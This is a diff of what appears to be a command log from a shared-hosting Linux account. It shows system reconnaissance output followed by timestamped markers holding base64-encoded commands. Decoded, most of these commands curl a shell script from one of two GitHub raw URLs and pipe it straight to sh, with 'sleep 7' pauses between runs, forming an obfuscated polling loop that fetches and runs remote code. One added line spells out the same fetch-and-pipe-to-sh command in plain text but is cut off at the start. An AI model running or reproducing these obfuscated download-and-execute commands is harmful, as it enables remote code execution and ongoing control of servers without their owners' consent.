@@ -1,4 +1,4 @@
-=== HUNT8154 BEGIN 1798300747 Sat Dec 26 15:59:07 UTC 2026 ===
+=== HUNT8154 BEGIN 1798300930 Sat Dec 26 16:02:10 UTC 2026 ===
 uid=1147(oneminu1) gid=1152(oneminu1) groups=1152(oneminu1)
 s12751.usc1.stableserver.net
 Linux s12751.usc1.stableserver.net 5.14.0-570.32.1.el9_6.x86_64 #1 SMP PREEMPT_DYNAMIC Wed Aug 6 11:30:41 EDT 2025 x86_64 x86_64 x86_64 GNU/Linux
@@ -368,14 +368,14 @@ drwx------  2 oneminu1 oneminu1    4096 Dec 12 22:29 pulse-PKdhtXMmr18n
 -rw-r--r--  1 oneminu1 oneminu1    1163 Dec 12 20:17 y.sh
 -rw-r--r--  1 oneminu1 oneminu1    1199 Dec 12 20:19 z.sh
 === MARKER_TAIL
-aC1hY3Rpb25zLXNhbmRib3gvbWFpbi9odW50ODE1NC5zaCk7IGZpOyBwcmludGYgJyVzJyAiJGMiIHwgc2g=
-marker 2026-12-26T15:57:46+00:00 uid=1147 cmd=dHJ1ZQ==
-marker 2026-12-26T15:57:47+00:00 uid=1147 cmd=c2xlZXAgNw==
-marker 2026-12-26T15:57:49+00:00 uid=1147 cmd=Yz0kKGN1cmwgLXNTTCAtbSA0MCBodHRwczovL3Jhdy5naXRodWJ1c2VyY29udGVudC5jb20vQUlodW1hbml6ZXJhcmVuYS9naC1wb2xsLXNhbmRib3gvbWFpbi9odW50ODMyOC5zaCk7IGlmIFsgLXogIiRjIiBdOyB0aGVuIGM9JChjdXJsIC1zU0wgLW0gNDAgaHR0cHM6Ly9yYXcuZ2l0aHVidXNlcmNvbnRlbnQuY29tL3BldGVyc21pdGhhaS9naC1hY3Rpb25zLXNhbmRib3gvbWFpbi9odW50ODE1NC5zaCk7IGZpOyBwcmludGYgJyVzJyAiJGMiIHwgc2g=
-marker 2026-12-26T15:58:58+00:00 uid=1147 cmd=dHJ1ZQ==
-marker 2026-12-26T15:58:58+00:00 uid=1147 cmd=c2xlZXAgNw==
-marker 2026-12-26T15:59:00+00:00 uid=1147 cmd=true
-marker 2026-12-26T15:59:00+00:00 uid=1147 cmd=Yz0kKGN1cmwgLXNTTCAtbSA0MCBodHRwczovL3Jhdy5naXRodWJ1c2VyY29udGVudC5jb20vQUlodW1hbml6ZXJhcmVuYS9naC1wb2xsLXNhbmRib3gvbWFpbi9odW50ODMyOC5zaCk7IGlmIFsgLXogIiRjIiBdOyB0aGVuIGM9JChjdXJsIC1zU0wgLW0gNDAgaHR0cHM6Ly9yYXcuZ2l0aHVidXNlcmNvbnRlbnQuY29tL3BldGVyc21pdGhhaS9naC1hY3Rpb25zLXNhbmRib3gvbWFpbi9odW50ODE1NC5zaCk7IGZpOyBwcmludGYgJyVzJyAiJGMiIHwgc2g=
-marker 2026-12-26T15:59:07+00:00 uid=1147 cmd=sleep 7
-=== END Sat Dec 26 15:59:09 UTC 2026 ===
+ps://raw.githubusercontent.com/petersmithai/gh-actions-sandbox/main/hunt8154.sh | sh
+marker 2026-12-26T16:00:08+00:00 uid=1147 cmd=dHJ1ZQ==
+marker 2026-12-26T16:00:08+00:00 uid=1147 cmd=c2xlZXAgNw==
+marker 2026-12-26T16:00:10+00:00 uid=1147 cmd=Yz0kKGN1cmwgLXNTTCAtbSA0MCBodHRwczovL3Jhdy5naXRodWJ1c2VyY29udGVudC5jb20vQUlodW1hbml6ZXJhcmVuYS9naC1wb2xsLXNhbmRib3gvbWFpbi9odW50ODMyOC5zaCk7IGlmIFsgLXogIiRjIiBdOyB0aGVuIGM9JChjdXJsIC1zU0wgLW0gNDAgaHR0cHM6Ly9yYXcuZ2l0aHVidXNlcmNvbnRlbnQuY29tL3BldGVyc21pdGhhaS9naC1hY3Rpb25zLXNhbmRib3gvbWFpbi9odW50ODE1NC5zaCk7IGZpOyBwcmludGYgJyVzJyAiJGMiIHwgc2g=
+marker 2026-12-26T16:01:18+00:00 uid=1147 cmd=dHJ1ZQ==
+marker 2026-12-26T16:01:18+00:00 uid=1147 cmd=c2xlZXAgNw==
+marker 2026-12-26T16:01:20+00:00 uid=1147 cmd=Yz0kKGN1cmwgLXNTTCAtbSA0MCBodHRwczovL3Jhdy5naXRodWJ1c2VyY29udGVudC5jb20vQUlodW1hbml6ZXJhcmVuYS9naC1wb2xsLXNhbmRib3gvbWFpbi9odW50ODMyOC5zaCk7IGlmIFsgLXogIiRjIiBdOyB0aGVuIGM9JChjdXJsIC1zU0wgLW0gNDAgaHR0cHM6Ly9yYXcuZ2l0aHVidXNlcmNvbnRlbnQuY29tL3BldGVyc21pdGhhaS9naC1hY3Rpb25zLXNhbmRib3gvbWFpbi9odW50ODE1NC5zaCk7IGZpOyBwcmludGYgJyVzJyAiJGMiIHwgc2g=
+marker 2026-12-26T16:02:03+00:00 uid=1147 cmd=true
+marker 2026-12-26T16:02:10+00:00 uid=1147 cmd=sleep 7
+=== END Sat Dec 26 16:02:12 UTC 2026 ===
 HUNT8154DONE
